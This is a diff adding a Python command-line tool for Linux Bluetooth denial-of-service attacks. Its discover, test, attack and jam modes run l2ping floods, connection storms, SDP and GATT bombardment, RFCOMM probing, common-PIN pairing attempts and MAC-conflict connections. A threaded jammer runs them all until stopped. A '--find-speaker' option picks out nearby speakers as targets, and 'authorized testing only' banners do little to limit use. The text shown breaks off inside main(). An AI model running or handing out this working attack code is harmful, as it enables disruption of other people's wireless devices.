@@ -1,0 +1,967 @@
+#!/usr/bin/env python3
+"""
+Unified Bluetooth deauth CLI for authorized security testing only.
+
+Subcommands:
+  discover  - Scan and list nearby Bluetooth devices (no deauth).
+  test      - One-shot tester on your own devices (L2CAP, connection storm, GATT, bluetoothctl).
+  attack    - One-shot attack sequence (L2PING flood, connection storm, SDP, RFCOMM).
+  jam       - Constant jammer: parallel attacks until Ctrl+C (L2ping, inquiry, SDP, etc.).
+
+Use only on devices you own. Requires root and Linux Bluetooth stack (bluez, hciconfig, etc.).
+"""
+
+import subprocess
+import time
+import sys
+import os
+import argparse
+import random
+import threading
+import signal
+from datetime import datetime
+
+# Default USB IDs for ZEXMTE Realtek Bluetooth 5.4 Radio
+DEFAULT_VENDOR_ID = "0bda"
+DEFAULT_PRODUCT_ID = "a728"
+
+_output_lock = threading.Lock()
+_jammer_ref = None
+
+
+def _safe_print(*args, **kwargs):
+    """Print under global output lock so output is never garbled."""
+    with _output_lock:
+        print(*args, **kwargs, flush=True)
+
+
+def find_adapter(vendor_id=None, product_id=None):
+    """
+    Find HCI interface for a Bluetooth adapter by USB vendor/product ID (via sysfs).
+    Returns e.g. 'hci0'. Falls back to first available adapter if no match.
+    """
+    vendor_id = (vendor_id or DEFAULT_VENDOR_ID).lower().replace("0x", "")
+    product_id = (product_id or DEFAULT_PRODUCT_ID).lower().replace("0x", "")
+    bt_class = "/sys/class/bluetooth"
+    if not os.path.isdir(bt_class):
+        return "hci0"
+    hci_list = sorted([d for d in os.listdir(bt_class) if d.startswith("hci")])
+    if not hci_list:
+        return "hci0"
+    for hci in hci_list:
+        device_link = os.path.join(bt_class, hci, "device")
+        if not os.path.exists(device_link):
+            continue
+        try:
+            path = os.path.realpath(device_link)
+            while path and path != "/":
+                parent = os.path.dirname(path)
+                v_file = os.path.join(path, "idVendor")
+                p_file = os.path.join(path, "idProduct")
+                if os.path.isfile(v_file) and os.path.isfile(p_file):
+                    with open(v_file) as f:
+                        v = f.read().strip().lower().replace("0x", "")
+                    with open(p_file) as f:
+                        p = f.read().strip().lower().replace("0x", "")
+                    if v == vendor_id and p == product_id:
+                        return hci
+                path = parent
+        except (OSError, IOError):
+            continue
+    return hci_list[0]
+
+
+def get_interface(adapter_override=None):
+    """Resolve HCI interface from override, env BLUETOOTH_ADAPTER, or auto-detect."""
+    if adapter_override:
+        return adapter_override
+    return os.environ.get("BLUETOOTH_ADAPTER") or find_adapter()
+
+
+# ---------------------------------------------------------------------------
+# Discover (from deauth.py)
+# ---------------------------------------------------------------------------
+
+def cmd_discover(interface, target_macs=None):
+    """Discovery only: enable discovery, deep scan, optionally filter by MACs."""
+    print("[*] Enabling Bluetooth discovery...")
+    subprocess.run(["sudo", "pkill", "-f", "bluetoothctl"], capture_output=True)
+    subprocess.run(["sudo", "hciconfig", interface, "down"], capture_output=True)
+    time.sleep(1)
+    subprocess.run(["sudo", "hciconfig", interface, "up"], capture_output=True)
+    subprocess.run(["sudo", "hciconfig", interface, "piscan"], capture_output=True)
+    print("[+] Adapter set to discoverable")
+
+    devices = {}
+    print("[*] Method 1: hcitool scan")
+    try:
+        r = subprocess.run(
+            ["sudo", "hcitool", "-i", interface, "scan", "--flush"],
+            capture_output=True,
+            text=True,
+            timeout=30,
+        )
+        if r.stdout:
+            for line in r.stdout.split("\n"):
+                if "\t" in line:
+                    parts = [p.strip() for p in line.split("\t") if p.strip()]
+                    if len(parts) >= 2:
+                        devices[parts[0]] = parts[1]
+                    elif len(parts) == 1:
+                        devices[parts[0]] = "Unknown"
+    except (subprocess.TimeoutExpired, FileNotFoundError):
+        pass
+
+    print("[*] Method 2: bluetoothctl scan")
+    try:
+        scan_cmd = "scan on\nsleep 15\ndevices\nexit\n"
+        r = subprocess.run(
+            ["bluetoothctl"],
+            input=scan_cmd,
+            capture_output=True,
+            text=True,
+            timeout=25,
+        )
+        if r.stdout:
+            for line in r.stdout.split("\n"):
+                if "Device" in line:
+                    parts = line.split()
+                    if len(parts) >= 2:
+                        mac = parts[1]
+                        name = " ".join(parts[2:]) if len(parts) > 2 else "Unknown"
+                        devices[mac] = name
+    except (subprocess.TimeoutExpired, FileNotFoundError):
+        pass
+
+    print("[*] Method 3: BLE scan")
+    try:
+        lescan = subprocess.Popen(
+            ["sudo", "hcitool", "-i", interface, "lescan"],
+            stdout=subprocess.PIPE,
+            stderr=subprocess.PIPE,
+        )
+        time.sleep(10)
+        lescan.terminate()
+        out, _ = lescan.communicate(timeout=3)
+        for line in out.decode().split("\n"):
+            if line and not line.startswith("LE"):
+                parts = line.split()
+                if len(parts) >= 2 and len(parts[0]) == 17:
+                    devices[parts[0]] = parts[1] if len(parts) > 1 else "BLE Device"
+    except Exception:
+        pass
+
+    if target_macs:
+        filtered = {m: n for m, n in devices.items() if m in target_macs}
+        print(f"\n[*] Target devices found: {len(filtered)}/{len(target_macs)}")
+        return filtered
+    print(f"\n[*] Total devices found: {len(devices)}")
+    return devices
+
+
+# ---------------------------------------------------------------------------
+# Test (BluetoothDeauthTester from bluetooth-deauth.py)
+# ---------------------------------------------------------------------------
+
+class BluetoothDeauthTester:
+    """One-shot tester: L2CAP flood, connection storm, GATT, bluetoothctl disconnect. For your own devices only."""
+
+    def __init__(self, target_macs=None, adapter=None):
+        self.targets = target_macs or []
+        self.running = False
+        self.interface = get_interface(adapter)
+        if adapter or os.environ.get("BLUETOOTH_ADAPTER"):
+            pass
+        elif self.interface != "hci0":
+            print(f"[*] Using adapter: {self.interface} (Realtek 0bda:a728 or override)")
+        else:
+            try:
+                first = sorted(d for d in os.listdir("/sys/class/bluetooth") if d.startswith("hci"))[0]
+                if first != "hci0":
+                    self.interface = first
+                    print(f"[!] Realtek 0bda:a728 not found; using first adapter: {self.interface}")
+            except (OSError, IndexError):
+                pass
+
+    def setup_environment(self):
+        subprocess.run(["sudo", "systemctl", "start", "bluetooth"], capture_output=True)
+        time.sleep(2)
+        subprocess.run(["sudo", "hciconfig", self.interface, "up"], capture_output=True)
+        time.sleep(1)
+        subprocess.run(["sudo", "hciconfig", self.interface, "piscan"], capture_output=True)
+        print("[+] Environment ready")
+
+    def get_connected_devices(self):
+        connected = []
+        try:
+            r = subprocess.run(
+                ["sudo", "hcitool", "-i", self.interface, "con"],
+                capture_output=True,
+                text=True,
+                timeout=10,
+            )
+            if not r.stdout or r.returncode != 0:
+                return connected
+            for line in r.stdout.strip().split("\n"):
+                line = line.strip()
+                if not line or line.lower() == "connections:":
+                    continue
+                parts = line.split()
+                mac = (parts[0].strip() if parts else None)
+                if mac and len(mac) == 17 and mac.count(":") == 5:
+                    connected.append({"mac": mac, "name": None, "connected": True, "paired": None})
+        except (subprocess.TimeoutExpired, FileNotFoundError, IndexError):
+            pass
+        for dev in connected:
+            try:
+                r = subprocess.run(
+                    ["bluetoothctl", "info", dev["mac"]],
+                    capture_output=True,
+                    text=True,
+                    timeout=5,
+                )
+                if r.stdout:
+                    for info_line in r.stdout.split("\n"):
+                        if info_line.strip().startswith("Name:"):
+                            dev["name"] = info_line.split(":", 1)[1].strip()
+                        if info_line.strip().startswith("Connected:"):
+                            dev["connected"] = "yes" in info_line.lower()
+                        if info_line.strip().startswith("Paired:"):
+                            dev["paired"] = "yes" in info_line.lower()
+            except (subprocess.TimeoutExpired, FileNotFoundError):
+                pass
+        return connected
+
+    def discover_nearby_devices(self, scan_duration_sec=12):
+        seen = {}
+        try:
+            r = subprocess.run(
+                ["sudo", "hcitool", "-i", self.interface, "scan"],
+                capture_output=True,
+                text=True,
+                timeout=scan_duration_sec + 5,
+            )
+            if not r.stdout:
+                return []
+            for line in r.stdout.strip().split("\n"):
+                line = line.strip()
+                if not line or line.startswith("Scanning"):
+                    continue
+                parts = line.split(None, 1)
+                mac = (parts[0].strip() if parts else "").upper()
+                name = (parts[1].strip() if len(parts) > 1 else "") or None
+                if mac and len(mac) == 17 and mac.count(":") == 5:
+                    seen[mac] = {"mac": mac, "name": name, "device_class_hex": None, "is_likely_speaker": False}
+        except (subprocess.TimeoutExpired, FileNotFoundError) as e:
+            print(f"[!] Scan failed: {e}", file=sys.stderr)
+            return []
+        for mac, dev in list(seen.items()):
+            try:
+                r = subprocess.run(
+                    ["sudo", "hcitool", "-i", self.interface, "info", mac],
+                    capture_output=True,
+                    text=True,
+                    timeout=5,
+                )
+                if r.stdout:
+                    for info_line in r.stdout.split("\n"):
+                        s = info_line.strip()
+                        if s.startswith("Device Name:"):
+                            name = s.split(":", 1)[1].strip()
+                            if name:
+                                dev["name"] = name
+                        if s.startswith("Device Class:"):
+                            raw = s.split(":", 1)[1].strip()
+                            if raw.startswith("0x"):
+                                dev["device_class_hex"] = raw
+                                try:
+                                    cod = int(raw, 16)
+                                    major = (cod >> 8) & 0x1F
+                                    name_lower = (dev.get("name") or "").lower()
+                                    if major == 0x04:
+                                        dev["is_likely_speaker"] = True
+                                    if any(kw in name_lower for kw in ("speaker", "jbl", "sound", "earbud", "earphone", "headphone", "boom", "pill")):
+                                        dev["is_likely_speaker"] = True
+                                except ValueError:
+                                    pass
+            except (subprocess.TimeoutExpired, FileNotFoundError):
+                pass
+        return list(seen.values())
+
+    def verify_devices(self):
+        print("[*] Scanning for target devices...")
+        result = subprocess.run(
+            ["sudo", "hcitool", "-i", self.interface, "scan"],
+            capture_output=True,
+            text=True,
+            timeout=30,
+        )
+        found = []
+        for target in self.targets:
+            if target in (result.stdout or ""):
+                print(f"[+] Found target: {target}")
+                found.append(target)
+            else:
+                print(f"[-] Target not found: {target}")
+        return found
+
+    def method1_l2ping_flood(self, target_mac):
+        cmd = ["sudo", "l2ping", "-i", self.interface, "-s", "600", "-f", target_mac]
+        process = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+        time.sleep(5)
+        process.terminate()
+        print(f"[+] L2CAP flood test completed for {target_mac}")
+
+    def method2_connection_storm(self, target_mac):
+        for i in range(20):
+            try:
+                subprocess.run(["sudo", "hcitool", "-i", self.interface, "cc", target_mac], timeout=1, capture_output=True)
+                subprocess.run(["sudo", "hcitool", "-i", self.interface, "dc", target_mac], timeout=1, capture_output=True)
+                print(f"  Cycle {i+1}: Connect/Disconnect")
+                time.sleep(0.1)
+            except subprocess.TimeoutExpired:
+                print(f"  Cycle {i+1}: Timeout")
+        print("[+] Connection storm test completed")
+
+    def method3_gatt_bombardment(self, target_mac):
+        for i in range(10):
+            try:
+                proc = subprocess.Popen(
+                    ["sudo", "gatttool", "-b", target_mac, "-I"],
+                    stdin=subprocess.PIPE,
+                    stdout=subprocess.PIPE,
+                    stderr=subprocess.PIPE,
+                    text=True,
+                )
+                for c in ["connect\n", "primary\n", "disconnect\n"]:
+                    proc.stdin.write(c)
+                    proc.stdin.flush()
+                    time.sleep(0.1)
+                proc.terminate()
+                print(f"  GATT cycle {i+1} completed")
+            except Exception as e:
+                print(f"  GATT cycle {i+1} failed: {e}")
+
+    def method4_bluez_disconnect(self, target_mac):
+        bluetoothctl_commands = f"disconnect {target_mac}\nquit\n"
+        proc = subprocess.Popen(
+            ["sudo", "bluetoothctl"],
+            stdin=subprocess.PIPE,
+            stdout=subprocess.PIPE,
+            text=True,
+        )
+        proc.communicate(input=bluetoothctl_commands)
+        print("[+] Bluetoothctl disconnect executed")
+
+    def run_comprehensive_test(self, target_mac):
+        print(f"\n{'='*60}\n[*] Starting comprehensive test for {target_mac}\n{'='*60}")
+        start_time = time.time()
+        methods = [
+            ("L2CAP Flood", self.method1_l2ping_flood),
+            ("Connection Storm", self.method2_connection_storm),
+            ("GATT Bombardment", self.method3_gatt_bombardment),
+            ("Bluetoothctl DC", self.method4_bluez_disconnect),
+        ]
+        for method_name, method_func in methods:
+            print(f"\n[*] Testing: {method_name}")
+            try:
+                method_func(target_mac)
+            except Exception as e:
+                print(f"[-] Method failed: {e}")
+            time.sleep(2)
+        print(f"\n[+] Comprehensive test completed in {time.time() - start_time:.2f} seconds")
+
+    def monitor_results(self, duration=30):
+        print(f"\n[*] Monitoring for reconnections for {duration} seconds...")
+        for i in range(duration // 5):
+            result = subprocess.run(
+                ["sudo", "hcitool", "-i", self.interface, "con"],
+                capture_output=True,
+                text=True,
+            )
+            connections = len([line for line in (result.stdout or "").split("\n") if any(t in line for t in self.targets)])
+            print(f"  {i*5}s: {connections} target devices connected")
+            time.sleep(5)
+
+    def cleanup(self):
+        print("\n[*] Cleaning up...")
+        subprocess.run(["sudo", "pkill", "-f", "l2ping"], capture_output=True)
+        subprocess.run(["sudo", "pkill", "-f", "gatttool"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "reset"], capture_output=True)
+        print("[+] Cleanup completed")
+
+
+# ---------------------------------------------------------------------------
+# Attack (from deauth-attack.py, refactored: no shell=True, use interface)
+# ---------------------------------------------------------------------------
+
+class TargetedBluetoothAttacker:
+    """One-shot attack: L2PING flood, connection storm, SDP bomb, RFCOMM scan. For authorized testing only."""
+
+    def __init__(self, target_mac, interface):
+        self.target = target_mac
+        self.interface = interface
+
+    def setup_adapter(self):
+        subprocess.run(["sudo", "pkill", "-f", "bluetoothd"], capture_output=True)
+        subprocess.run(["sudo", "pkill", "-f", "bluetoothctl"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "down"], capture_output=True)
+        time.sleep(1)
+        subprocess.run(["sudo", "hciconfig", self.interface, "up"], capture_output=True)
+        time.sleep(1)
+        subprocess.run(["sudo", "hciconfig", self.interface, "piscan"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "lm", "master"], capture_output=True)
+        print("[+] Adapter ready for attack")
+
+    def aggressive_scan(self):
+        for i, method in enumerate([
+            lambda: subprocess.run(["sudo", "timeout", "10", "hcitool", "-i", self.interface, "scan", "--flush"], capture_output=True, text=True),
+            lambda: subprocess.run(["sudo", "timeout", "8", "hcitool", "-i", self.interface, "lescan"], capture_output=True, text=True),
+            lambda: subprocess.run(["sudo", "hcitool", "-i", self.interface, "inq", "--length=8"], capture_output=True, text=True),
+        ], 1):
+            result = method()
+            out = (result.stdout or "") + (result.stderr or "")
+            if self.target in out:
+                print(f"  [+] Target found with method {i}!")
+                return True
+        return False
+
+    def force_detection(self):
+        result = subprocess.run(["sudo", "hcitool", "-i", self.interface, "cc", self.target], capture_output=True, text=True, timeout=3)
+        if result.returncode == 0:
+            print("  [+] Direct connection successful!")
+            subprocess.run(["sudo", "hcitool", "-i", self.interface, "dc", self.target], capture_output=True)
+            return True
+        result = subprocess.run(["sudo", "l2ping", "-c", "2", "-i", self.interface, self.target], capture_output=True, text=True, timeout=5)
+        if result.stdout and "bytes from" in result.stdout:
+            print("  [+] Device responds to L2PING!")
+            return True
+        result = subprocess.run(["sudo", "hcitool", "-i", self.interface, "info", self.target], capture_output=True, text=True, timeout=3)
+        if result.stdout and "Device Name:" in result.stdout:
+            print("  [+] Got device info!")
+            return True
+        return False
+
+    def deauth_l2ping(self):
+        sizes = [200, 400, 600, 800, 1000, 1400]
+        processes = []
+        for size in sizes:
+            proc = subprocess.Popen(
+                ["sudo", "l2ping", "-i", self.interface, "-s", str(size), "-f", self.target],
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+            )
+            processes.append(proc)
+        time.sleep(15)
+        for proc in processes:
+            try:
+                proc.terminate()
+                proc.wait(timeout=2)
+            except (ProcessLookupError, subprocess.TimeoutExpired):
+                pass
+        print("[+] L2PING flood completed")
+
+    def deauth_connection_storm(self):
+        for i in range(50):
+            try:
+                subprocess.run(["sudo", "hcitool", "-i", self.interface, "cc", self.target], capture_output=True, timeout=0.5)
+                time.sleep(0.05)
+                subprocess.run(["sudo", "hcitool", "-i", self.interface, "dc", self.target], capture_output=True, timeout=0.5)
+                if i % 10 == 0:
+                    print(f"  Cycle {i+1}/50")
+            except (subprocess.TimeoutExpired, Exception):
+                continue
+        print("[+] Connection storm completed")
+
+    def deauth_sdp_bomb(self):
+        for i in range(20):
+            try:
+                result = subprocess.run(["sudo", "sdptool", "browse", self.target], capture_output=True, text=True, timeout=2)
+                if result.stderr and "Failed to connect" not in result.stderr:
+                    print(f"  SDP request {i+1}/20 succeeded")
+            except (subprocess.TimeoutExpired, Exception):
+                pass
+            time.sleep(0.1)
+        print("[+] SDP bombardment completed")
+
+    def deauth_rfcomm_scan(self):
+        for channel in range(1, 31):
+            try:
+                result = subprocess.run(
+                    ["sudo", "timeout", "1", "rfcomm", "connect", "0", self.target, str(channel)],
+                    capture_output=True,
+                    text=True,
+                )
+                if result.stderr and "Connection failed" not in (result.stderr or ""):
+                    print(f"  [+] RFCOMM channel {channel} is open!")
+                    for _ in range(5):
+                        subprocess.run(["sudo", "timeout", "1", "rfcomm", "connect", "0", self.target, str(channel)], capture_output=True)
+            except Exception:
+                continue
+        print("[+] RFCOMM scan completed")
+
+    def run_attack(self):
+        print(f"\n{'='*60}\nCOMPREHENSIVE DEAUTH ATTACK ON: {self.target}\n{'='*60}")
+        for name, fn in [
+            ("L2PING Flood", self.deauth_l2ping),
+            ("Connection Storm", self.deauth_connection_storm),
+            ("SDP Bomb", self.deauth_sdp_bomb),
+            ("RFCOMM Scan", self.deauth_rfcomm_scan),
+        ]:
+            print(f"\n[*] Executing: {name}")
+            try:
+                fn()
+            except Exception as e:
+                print(f"  [-] {name} failed: {e}")
+            time.sleep(3)
+        print(f"\n{'='*60}\nATTACK COMPLETED\n{'='*60}")
+
+    def cleanup(self):
+        subprocess.run(["sudo", "pkill", "-f", "l2ping"], capture_output=True)
+        subprocess.run(["sudo", "pkill", "-f", "rfcomm"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "reset"], capture_output=True)
+        print("[+] Cleanup complete")
+
+
+# ---------------------------------------------------------------------------
+# Jam (ConstantBluetoothJammer from deauth-constant-jammer.py)
+# ---------------------------------------------------------------------------
+
+class ConstantBluetoothJammer:
+    """Constant jammer: parallel L2ping, inquiry, connection storm, SDP, etc. Ctrl+C to stop."""
+
+    def __init__(self, target_mac, interface, skip_kill_bluetoothd=False, log_file=None):
+        self.target = target_mac
+        self.interface = interface
+        self.skip_kill_bluetoothd = skip_kill_bluetoothd
+        self.running = False
+        self.attack_threads = []
+        self.l2ping_procs = []
+        self.log_file = log_file or f"jammer_log_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+
+    def setup_environment(self):
+        _safe_print("[*] Initializing Bluetooth jammer...")
+        if not self.skip_kill_bluetoothd:
+            subprocess.run(["sudo", "pkill", "-9", "bluetoothd"], capture_output=True)
+            subprocess.run(["sudo", "pkill", "-9", "bluetoothctl"], capture_output=True)
+            time.sleep(1)
+        else:
+            _safe_print("[*] Keeping bluetoothd running")
+        subprocess.run(["sudo", "hciconfig", self.interface, "down"], capture_output=True)
+        time.sleep(1)
+        subprocess.run(["sudo", "hciconfig", self.interface, "up"], capture_output=True)
+        time.sleep(1)
+        subprocess.run(["sudo", "hciconfig", self.interface, "piscan"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "lm", "master"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "txpower", "nosleep"], capture_output=True)
+        _safe_print("[+] Adapter configured")
+
+    def log_event(self, message):
+        timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        log_msg = f"[{timestamp}] {message}"
+        with _output_lock:
+            print(log_msg, flush=True)
+            try:
+                with open(self.log_file, "a") as f:
+                    f.write(log_msg + "\n")
+            except OSError:
+                pass
+
+    def monitor_target(self):
+        last_connected = None
+        tick = 0
+        while self.running:
+            try:
+                result = subprocess.run(
+                    ["sudo", "hcitool", "-i", self.interface, "con"],
+                    capture_output=True,
+                    text=True,
+                    timeout=2,
+                )
+                connected = self.target.upper() in (result.stdout or "").upper()
+                if last_connected is not connected or (tick % 6 == 0):
+                    self.log_event("TARGET CONNECTED" if connected else "Target not connected")
+                last_connected = connected
+                tick += 1
+                time.sleep(10)
+            except Exception as e:
+                self.log_event(f"Monitor error: {e}")
+                time.sleep(5)
+
+    def attack_l2ping_flood(self):
+        size, num_workers = 600, 8
+        while self.running:
+            try:
+                self.l2ping_procs.clear()
+                for _ in range(num_workers):
+                    if not self.running:
+                        break
+                    proc = subprocess.Popen(
+                        ["sudo", "l2ping", "-i", self.interface, "-s", str(size), "-f", self.target],
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                    )
+                    self.l2ping_procs.append(proc)
+                while self.running and any(p.poll() is None for p in self.l2ping_procs):
+                    time.sleep(1)
+                for p in self.l2ping_procs:
+                    try:
+                        p.terminate()
+                        p.wait(timeout=2)
+                    except (ProcessLookupError, subprocess.TimeoutExpired):
+                        pass
+                self.l2ping_procs.clear()
+            except Exception as e:
+                self.log_event(f"L2PING error: {e}")
+                for p in self.l2ping_procs:
+                    try:
+                        p.terminate()
+                    except ProcessLookupError:
+                        pass
+                time.sleep(1)
+
+    def attack_inquiry_flood(self):
+        while self.running:
+            try:
+                proc = subprocess.Popen(
+                    ["sudo", "hcitool", "-i", self.interface, "inq", "--length=2"],
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                )
+                start = time.time()
+                while self.running and (time.time() - start) < 2:
+                    time.sleep(0.2)
+                try:
+                    proc.terminate()
+                    proc.wait(timeout=1)
+                except (ProcessLookupError, subprocess.TimeoutExpired):
+                    proc.kill()
+            except Exception as e:
+                self.log_event(f"Inquiry flood error: {e}")
+                time.sleep(1)
+
+    def attack_connection_storm(self):
+        while self.running:
+            try:
+                for _ in range(30):
+                    if not self.running:
+                        break
+                    p = subprocess.Popen(
+                        ["sudo", "hcitool", "-i", self.interface, "cc", self.target],
+                        stdout=subprocess.DEVNULL,
+                        stderr=subprocess.DEVNULL,
+                    )
+                    time.sleep(0.35)
+                    try:
+                        p.terminate()
+                        p.wait(timeout=0.5)
+                    except (ProcessLookupError, subprocess.TimeoutExpired):
+                        p.kill()
+                    subprocess.run(["sudo", "hcitool", "-i", self.interface, "dc", self.target], capture_output=True, timeout=0.5)
+                    time.sleep(0.05)
+                time.sleep(0.5)
+            except Exception as e:
+                self.log_event(f"Connection storm error: {e}")
+                time.sleep(1)
+
+    def attack_sdp_bombardment(self):
+        cycle = 0
+        while self.running:
+            try:
+                for i in range(30):
+                    if not self.running:
+                        break
+                    subprocess.run(["sudo", "sdptool", "browse", self.target], capture_output=True, timeout=3)
+                    time.sleep(0.15)
+                cycle += 1
+                if cycle % 5 == 0:
+                    self.log_event("SDP bombardment cycle")
+                time.sleep(2)
+            except Exception as e:
+                self.log_event(f"SDP error: {e}")
+                time.sleep(2)
+
+    def attack_pairing_spoof(self):
+        while self.running:
+            try:
+                for pin in ["0000", "1234", "9999"]:
+                    if not self.running:
+                        break
+                    subprocess.run(["sudo", "bluetoothctl", "remove", self.target], capture_output=True, timeout=1)
+                    subprocess.run(
+                        ["sudo", "bluetoothctl"],
+                        input=f"pair {self.target}\n{pin}\n".encode(),
+                        capture_output=True,
+                        timeout=2,
+                    )
+                    time.sleep(0.3)
+                time.sleep(4)
+            except Exception as e:
+                self.log_event(f"Pairing spoof: {e}")
+                time.sleep(3)
+
+    def attack_mac_conflict(self):
+        base_parts = [p.strip().zfill(2) for p in self.target.split(":")][:6]
+        if len(base_parts) != 6:
+            return
+        n = 0
+        while self.running:
+            try:
+                conflict = ":".join(base_parts[:5] + [f"{random.randint(0, 255):02x}"])
+                subprocess.run(
+                    ["sudo", "hcitool", "-i", self.interface, "cc", conflict],
+                    capture_output=True,
+                    timeout=1,
+                )
+                n += 1
+                if n % 10 == 0:
+                    self.log_event("MAC conflict cycle")
+                time.sleep(1.5)
+            except Exception as e:
+                self.log_event(f"MAC conflict: {e}")
+                time.sleep(3)
+
+    def start_attacks(self):
+        self.running = True
+        methods = [
+            self.attack_l2ping_flood,
+            self.attack_inquiry_flood,
+            self.attack_connection_storm,
+            self.attack_sdp_bombardment,
+            self.attack_pairing_spoof,
+            self.attack_mac_conflict,
+        ]
+        monitor_thread = threading.Thread(target=self.monitor_target, daemon=True)
+        monitor_thread.start()
+        self.attack_threads.append(monitor_thread)
+        for i, fn in enumerate(methods):
+            t = threading.Thread(target=fn, daemon=True)
+            t.start()
+            self.attack_threads.append(t)
+            self.log_event(f"Started attack thread {i+1}")
+        self.log_event(f"All attacks started against {self.target}. Press Ctrl+C to stop.")
+
+    def stop_attacks(self):
+        self.log_event("Stopping all attacks...")
+        self.running = False
+        for thread in self.attack_threads:
+            thread.join(timeout=2)
+        for p in getattr(self, "l2ping_procs", []):
+            try:
+                p.terminate()
+                p.wait(timeout=1)
+            except (ProcessLookupError, subprocess.TimeoutExpired, AttributeError):
+                pass
+        subprocess.run(["sudo", "pkill", "-9", "l2ping"], capture_output=True)
+        subprocess.run(["sudo", "pkill", "-9", "hcitool"], capture_output=True)
+        subprocess.run(["sudo", "pkill", "-9", "sdptool"], capture_output=True)
+        subprocess.run(["sudo", "hciconfig", self.interface, "reset"], capture_output=True)
+        self.log_event("All attacks stopped and cleaned up")
+
+    def run(self):
+        self.setup_environment()
+        self.log_event(f"Testing connection to target: {self.target}")
+        try:
+            result = subprocess.run(["sudo", "hcitool", "-i", self.interface, "info", self.target], capture_output=True, text=True, timeout=5)
+            if result.stdout and "Device Name:" in result.stdout:
+                for line in result.stdout.split("\n"):
+                    if "Device Name:" in line:
+                        self.log_event(f"Target identified: {line.split(':')[1].strip()}")
+                        break
+            else:
+                self.log_event("Warning: Could not get device info")
+        except Exception as e:
+            self.log_event(f"Error checking target: {e}. Continuing anyway...")
+        self.start_attacks()
+        try:
+            while self.running:
+                for _ in range(30):
+                    if not self.running:
+                        break
+                    time.sleep(1)
+                if self.running:
+                    self.log_event("=== Jammer still running ===")
+        except KeyboardInterrupt:
+            self.log_event("Interrupted by user (Ctrl+C)")
+        finally:
+            self.stop_attacks()
+
+
+def _sigint_handler(signum, frame):
+    global _jammer_ref
+    if _jammer_ref is not None:
+        _jammer_ref.running = False
+
+
+# ---------------------------------------------------------------------------
+# CLI
+# ---------------------------------------------------------------------------
+
+def parse_args():
+    parser = argparse.ArgumentParser(
+        description="Bluetooth deauth CLI for authorized testing (discover, test, attack, jam). Use only on devices you own.",
+    )
+    parser.add_argument("--adapter", metavar="HCI", help="Bluetooth adapter (e.g. hci0). Default: auto-detect Realtek 0bda:a728 or BLUETOOTH_ADAPTER.")
+    parser.add_argument("--target", metavar="MAC", action="append", dest="targets", help="Target MAC (repeat for multiple).")
+    sub = parser.add_subparsers(dest="command", required=True)
+
+    discover_p = sub.add_parser("discover", help="Scan and list nearby devices (no deauth).")
+    discover_p.add_argument("--duration", type=int, default=30, help="Approximate scan duration in seconds.")
+
+    test_p = sub.add_parser("test", help="One-shot tester on your own devices.")
+    test_p.add_argument("--list-connected", action="store_true", help="Only list connected devices and exit.")
+    test_p.add_argument("--find-speaker", action="store_true", help="Scan for nearby devices and list likely speakers.")
+
+    attack_p = sub.add_parser("attack", help="One-shot attack sequence.")
+    attack_p.add_argument("--no-scan", action="store_true", help="Skip scan/force-detection; assume target is reachable.")
+
+    jam_p = sub.add_parser("jam", help="Constant jammer until Ctrl+C.")
+    jam_p.add_argument("--no-kill-bluetoothd", action="store_true", help="Do not kill bluetoothd.")
+    jam_p.add_argument("--log", metavar="FILE", help="Log file path (default: jammer_log_<timestamp>.txt).")
+
+    return parser.parse_args()
+
+
+def main():
+    args = parse_args()
+    interface = get_interface(args.adapter)
+
+    if args.command == "discover":
+        print("=" * 60)
+        print("BLUETOOTH DEVICE DISCOVERY")
+        print("=" * 60)
+        devices = cmd_discover(interface, target_macs=args.targets)
+        print("\n[+] Devices found:")
+        for mac, name in (devices or {}).items():
+            print(f"  {mac}: {name}")
+        return
+
+    if args.command == "test":
+        default_devices = ["C4:30:18:43:D7:10", "F0:35:75:85:47:66"]
+        target_macs = args.targets if args.targets else default_devices
+        print("=" * 60)
+        print("BLUETOOTH DEAUTHENTICATION TEST SCRIPT")
+        print("FOR AUTHORIZED SECURITY TESTING ONLY")
+        print("=" * 60)
+        tester = BluetoothDeauthTester(target_macs=target_macs, adapter=args.adapter)
+        try:
+            tester.setup_environment()
+            connected_list = tester.get_connected_devices()
+            print(f"\n--- Connected to this adapter ({tester.interface}) ---")
+            if connected_list:
+                for d in connected_list:
+                    name = d.get("name") or "(unknown)"
+                    paired = "paired" if d.get("paired") else "not paired"
+                    print(f"  {d['mac']}  {name}  [{paired}]")
+            else:
+                print("  (none)")
+                print("  Tip: Use --find-speaker to discover nearby devices.")
+            print()
+            if args.list_connected:
+                print("[*] --list-connected: exiting.")
+                return
+            if args.find_speaker:
+                print("[*] Scanning for nearby devices...")
+                nearby = tester.discover_nearby_devices(scan_duration_sec=12)
+                print(f"\n--- Nearby devices ({len(nearby)} found) ---")
+                for d in nearby:
+                    print(f"  {d['mac']}  {d.get('name') or '(no name)'}  {d.get('device_class_hex') or ''}")
+                speakers = [d for d in nearby if d.get("is_likely_speaker")]
+                print("\n--- Likely speaker(s) ---")
+                for d in speakers:
+                    print(f"  {d['mac']}  {d.get('name') or '(no name)'}")
+                if not speakers:
+                    print("  (none identified; check list above)")
+                print("\n[*] Use: --target <MAC> with the speaker MAC.")
+                return
+            confirmation = input("\n[?] Are these YOUR devices? (yes/no): ")
+            if confirmation.lower() != "yes":
+                print("[!] Exiting - Only test devices you own!")
+                sys.exit(1)
+            verified = tester.verify_devices()
+            if not verified:
+                print("[-] No target devices found.")
+                sys.exit(1)
+            for device in verified:
+                tester.run_comprehensive_test(device)
+                time.sleep(5)
+            tester.monitor_results()
+            print("\n[+] TESTING COMPLETE")
+        except KeyboardInterrupt:
+            print("\n[!] Test interrupted")
+        except Exception as e:
+            print(f"\n[-] Error: {e}")
+        finally:
+            tester.cleanup()
+        return
+
